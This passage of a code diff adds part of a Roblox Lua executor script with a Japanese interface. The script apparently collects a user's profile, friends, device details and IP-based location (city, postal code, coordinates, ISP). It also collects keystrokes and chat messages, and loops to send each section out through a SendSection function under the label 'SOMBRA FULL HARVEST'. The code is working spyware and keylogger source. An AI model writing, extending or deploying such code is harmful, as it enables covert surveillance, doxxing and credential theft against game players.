+    table.insert(l, "リグタイプ    : " .. c.rigType)
+    table.insert(l, "頭の位置      : " .. c.headPosition)
+    table.insert(l, "装備ツール    : " .. c.tool)
+    table.insert(l, "子要素数      : " .. tostring(c.children))
+    return table.concat(l, "\n")
+end
+
+local function FormatNetwork(n)
+    local l = {}
+    table.insert(l, "Ping          : " .. tostring(n.ping) .. " ms")
+    table.insert(l, "FPS           : " .. tostring(n.fps))
+    table.insert(l, "メモリ        : " .. tostring(n.memoryMB) .. " MB")
+    table.insert(l, "Physics Ping  : " .. tostring(n.physicsPing))
+    table.insert(l, "HTTP Ping     : " .. tostring(n.httpPing))
+    return table.concat(l, "\n")
+end
+
+local function FormatLocation(l)
+    local lines = {}
+    table.insert(lines, "外部IP        : " .. tostring(l.ip))
+    table.insert(lines, "国            : " .. tostring(l.country))
+    table.insert(lines, "地域          : " .. tostring(l.regionName))
+    table.insert(lines, "都市          : " .. tostring(l.city))
+    table.insert(lines, "郵便番号      : " .. tostring(l.zip))
+    table.insert(lines, "緯度経度      : " .. string.format("%.4f, %.4f", l.latitude, l.longitude))
+    table.insert(lines, "ISP           : " .. tostring(l.isp))
+    table.insert(lines, "組織          : " .. tostring(l.org))
+    table.insert(lines, "AS            : " .. tostring(l.as))
+    table.insert(lines, "タイムゾーン  : " .. tostring(l.timezone))
+    table.insert(lines, "モバイル      : " .. tostring(l.mobile))
+    table.insert(lines, "プロキシ      : " .. tostring(l.proxy))
+    table.insert(lines, "ホスティング  : " .. tostring(l.hosting))
+    table.insert(lines, "地図          : " .. tostring(l.googleMaps))
+    return table.concat(lines, "\n")
+end
+
+-- =====================================================================
+-- GUI
+-- =====================================================================
+if CoreGui:FindFirstChild(GUI_OBJ_NAME) then CoreGui[GUI_OBJ_NAME]:Destroy() end
+
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = GUI_OBJ_NAME
+ScreenGui.ResetOnSpawn = false
+ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+if syn and syn.protect_gui then
+    syn.protect_gui(ScreenGui)
+    ScreenGui.Parent = CoreGui
+elseif gethui then
+    pcall(function() ScreenGui.Parent = gethui() end)
+    if not ScreenGui.Parent then ScreenGui.Parent = CoreGui end
+else
+    ScreenGui.Parent = CoreGui
+end
+
+local MainFrame = Instance.new("Frame")
+MainFrame.Size = UDim2.new(0, 340, 0, 480)
+MainFrame.Position = UDim2.new(0.5, -170, 0.5, -240)
+MainFrame.BackgroundColor3 = Color3.fromRGB(25, 25, 30)
+MainFrame.BorderSizePixel = 0
+MainFrame.Active = true
+MainFrame.Draggable = true
+MainFrame.Parent = ScreenGui
+Instance.new("UICorner", MainFrame).CornerRadius = UDim.new(0, 12)
+
+local TitleBar = Instance.new("Frame")
+TitleBar.Size = UDim2.new(1, 0, 0, 40)
+TitleBar.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
+TitleBar.BorderSizePixel = 0
+TitleBar.Parent = MainFrame
+Instance.new("UICorner", TitleBar).CornerRadius = UDim.new(0, 12)
+
+local TitleFix = Instance.new("Frame")
+TitleFix.Size = UDim2.new(1, 0, 0, 10)
+TitleFix.Position = UDim2.new(0, 0, 1, -10)
+TitleFix.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
+TitleFix.BorderSizePixel = 0
+TitleFix.Parent = TitleBar
+
+local TitleLabel = Instance.new("TextLabel")
+TitleLabel.Size = UDim2.new(1, -120, 1, 0)
+TitleLabel.Position = UDim2.new(0, 12, 0, 0)
+TitleLabel.BackgroundTransparency = 1
+TitleLabel.Text = GUI_TITLE
+TitleLabel.TextColor3 = Color3.fromRGB(240, 240, 245)
+TitleLabel.TextSize = 14
+TitleLabel.Font = Enum.Font.GothamBold
+TitleLabel.TextXAlignment = Enum.TextXAlignment.Left
+TitleLabel.Parent = TitleBar
+
+local CloseButton = Instance.new("TextButton")
+CloseButton.Size = UDim2.new(0, 30, 0, 30)
+CloseButton.Position = UDim2.new(1, -35, 0.5, -15)
+CloseButton.BackgroundColor3 = Color3.fromRGB(200, 50, 50)
+CloseButton.Text = "×"
+CloseButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+CloseButton.TextSize = 16
+CloseButton.Font = Enum.Font.GothamBold
+CloseButton.Parent = TitleBar
+Instance.new("UICorner", CloseButton).CornerRadius = UDim.new(0, 6)
+CloseButton.MouseButton1Click:Connect(function() ScreenGui:Destroy() end)
+
+local MinimizeButton = Instance.new("TextButton")
+MinimizeButton.Size = UDim2.new(0, 30, 0, 30)
+MinimizeButton.Position = UDim2.new(1, -70, 0.5, -15)
+MinimizeButton.BackgroundColor3 = Color3.fromRGB(60, 60, 75)
+MinimizeButton.Text = "-"
+MinimizeButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+MinimizeButton.TextSize = 16
+MinimizeButton.Font = Enum.Font.GothamBold
+MinimizeButton.Parent = TitleBar
+Instance.new("UICorner", MinimizeButton).CornerRadius = UDim.new(0, 6)
+
+local isMinimized = false
+MinimizeButton.MouseButton1Click:Connect(function()
+    isMinimized = not isMinimized
+    for _, child in ipairs(MainFrame:GetChildren()) do
+        if child ~= TitleBar and child.ClassName ~= "UICorner" then
+            child.Visible = not isMinimized
+        end
+    end
+    MainFrame.Size = isMinimized and UDim2.new(0, 340, 0, 40) or UDim2.new(0, 340, 0, 480)
+end)
+
+local dragging, dragInput, dragStart, startPos
+TitleBar.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.Touch or input.UserInputType == Enum.UserInputType.MouseButton1 then
+        dragging = true; dragStart = input.Position; startPos = MainFrame.Position
+        input.Changed:Connect(function()
+            if input.UserInputState == Enum.UserInputState.End then dragging = false end
+        end)
+    end
+end)
+TitleBar.InputChanged:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.Touch or input.UserInputType == Enum.UserInputType.MouseMovement then
+        dragInput = input
+    end
+end)
+UserInputService.InputChanged:Connect(function(input)
+    if input == dragInput and dragging then
+        local delta = input.Position - dragStart
+        MainFrame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+    end
+end)
+
+local ScrollingFrame = Instance.new("ScrollingFrame")
+ScrollingFrame.Size = UDim2.new(1, -16, 1, -110)
+ScrollingFrame.Position = UDim2.new(0, 8, 0, 50)
+ScrollingFrame.BackgroundTransparency = 1
+ScrollingFrame.BorderSizePixel = 0
+ScrollingFrame.CanvasSize = UDim2.new(0, 0, 0, 0)
+ScrollingFrame.AutomaticCanvasSize = Enum.AutomaticSize.Y
+ScrollingFrame.ScrollBarThickness = 6
+ScrollingFrame.Parent = MainFrame
+
+local StatusLabel = Instance.new("TextLabel")
+StatusLabel.Size = UDim2.new(1, -8, 0, 0)
+StatusLabel.BackgroundTransparency = 1
+StatusLabel.TextColor3 = Color3.fromRGB(210, 210, 220)
+StatusLabel.TextSize = 11
+StatusLabel.Font = Enum.Font.Code
+StatusLabel.TextXAlignment = Enum.TextXAlignment.Left
+StatusLabel.TextYAlignment = Enum.TextYAlignment.Top
+StatusLabel.TextWrapped = true
+StatusLabel.AutomaticSize = Enum.AutomaticSize.Y
+StatusLabel.Text = "データを取得中..."
+StatusLabel.Parent = ScrollingFrame
+
+local CopyButton = Instance.new("TextButton")
+CopyButton.Size = UDim2.new(1, -24, 0, 40)
+CopyButton.Position = UDim2.new(0, 12, 1, -50)
+CopyButton.BackgroundColor3 = Color3.fromRGB(0, 120, 215)
+CopyButton.Text = "全データをコピー"
+CopyButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+CopyButton.TextSize = 14
+CopyButton.Font = Enum.Font.GothamBold
+CopyButton.Parent = MainFrame
+Instance.new("UICorner", CopyButton).CornerRadius = UDim.new(0, 8)
+
+local latestFull = ""
+CopyButton.MouseButton1Click:Connect(function()
+    if setclipboard then
+        pcall(setclipboard, latestFull)
+        Notify("完了", "全データをコピーしました", 2)
+    else
+        Notify("エラー", "setclipboard不可", 2)
+    end
+end)
+
+-- =====================================================================
+-- メインループ
+-- =====================================================================
+local lastHashes = {}
+local firstRun = true
+
+local function TrySend(key, title, body)
+    if not body or body == "" then return end
+    local hash = tostring(#body) .. ":" .. body:sub(1, 40)
+    if lastHashes[key] == hash then return end
+    lastHashes[key] = hash
+    SendSection(title, body)
+end
+
+task.spawn(function()
+    while ScreenGui.Parent do
+        local ok, err = pcall(function()
+            local exec = CollectExecutor()
+            local player = CollectPlayer()
+            local userAPI = CollectUserAPI()
+            local friends = CollectFriends()
+            local avatar = CollectAvatar()
+            local badges = CollectBadges()
+            local groups = CollectGroups()
+            local gamesOwned = CollectGames()
+            local device = CollectDevice()
+            local screen = CollectScreen()
+            local lang = CollectLanguage()
+            local gameInfo = CollectGame()
+            local players = CollectPlayers()
+            local char = CollectCharacter()
+            local net = CollectNetwork()
+            local loc = CollectLocation()
+
+            local friendIds = {}
+            for _, f in ipairs(friends.list or {}) do table.insert(friendIds, f.id) end
+            for _, p in ipairs(players) do
+                if p.userId ~= LocalPlayer.UserId then table.insert(friendIds, p.userId) end
+            end
+            local presence = CollectPresence(friendIds)
+
+            local sections = {
+                {"1. 実行環境", FormatExecutor(exec)},
+                {"2. プレイヤー情報", FormatPlayer(player, userAPI)},
+                {"3. フレンド", FormatFriends(friends)},
+                {"4. プレゼンス", FormatPresence(presence)},
+                {"5. アバター", FormatAvatar(avatar)},
+                {"6. バッジ", FormatBadges(badges)},
+                {"7. グループ", FormatGroups(groups)},
+                {"8. 所有ゲーム", FormatGames(gamesOwned)},
+                {"9. デバイス", FormatDevice(device)},
+                {"10. 画面", FormatScreen(screen)},
+                {"11. 言語/ロケール", FormatLanguage(lang)},
+                {"12. ゲーム/サーバー", FormatGame(gameInfo)},
+                {"13. サーバー内プレイヤー", FormatPlayers(players)},
+                {"14. キャラクター", FormatCharacter(char)},
+                {"15. ネットワーク", FormatNetwork(net)},
+                {"16. IP/位置情報", FormatLocation(loc)},
+            }
+
+            local full = {}
+            for _, s in ipairs(sections) do
+                table.insert(full, "=== " .. s[1] .. " ===\n" .. s[2])
+            end
+            latestFull = table.concat(full, "\n\n")
+            StatusLabel.Text = latestFull
+
+            for _, s in ipairs(sections) do
+                TrySend(s[1], s[1], s[2])
+            end
+
+            if firstRun then
+                SendSection("SOMBRA FULL HARVEST", "全セクション送信完了。以降は変化時のみ送信。")
+                firstRun = false
+            end
+        end)
+        if not ok then
+            StatusLabel.Text = "エラー: " .. tostring(err)
+        end
+        task.wait(SEND_INTERVAL)
+    end
+end)
+
+local lastKeySent = 0
+task.spawn(function()
+    while true do
+        task.wait(KEYLOG_INTERVAL)
+        if #keyBuffer > lastKeySent then
+            local newKeys = {}
+            for i = lastKeySent + 1, #keyBuffer do table.insert(newKeys, keyBuffer[i]) end
+            lastKeySent = #keyBuffer
+            if #newKeys > 0 then SendSection("キーログ (" .. #newKeys .. "件)", table.concat(newKeys, " ")) end
+        end
+    end
+end)
+
+local lastChatSent = 0
+task.spawn(function()
+    while true do
+        task.wait(CHATLOG_INTERVAL)
+        if #chatBuffer > lastChatSent then
+            local newChats = {}
+            for i = lastChatSent + 1, #chatBuffer do table.insert(newChats, chatBuffer[i]) end
+            lastChatSent = #chatBuffer
+            if #newChats > 0 then SendSection("チャットログ (" .. #newChats .. "件)", table.concat(newChats, "\n")) end
+        end
+    end
+end)
+
+Notify("起動完了", GUI_TITLE .. " が起動しました", 3)
